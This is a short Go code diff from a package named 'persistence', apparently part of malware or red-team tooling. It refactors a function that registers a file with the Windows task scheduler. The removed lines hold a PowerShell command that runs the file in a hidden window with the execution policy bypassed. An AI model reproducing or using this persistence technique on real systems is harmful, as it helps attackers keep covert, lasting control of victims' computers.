@@ -1,16 +1,11 @@
 package persistence
 
 import (
-	"fmt"
-
 	"github.com/horobimasu/gotils"
 )
 
 func AddToScheduler(filePath string) error {
-	command := fmt.Sprintf(
-		"powershell -nop -w hidden -ep bypass -c \"& '%s'\"",
-		filePath,
-	)
+	command := getPersistenceCommand(_PERSISTENCE_NAME_SCHEDULER, filePath)
 
 	gotils.RunProgram(
 		"schtasks", "/change",
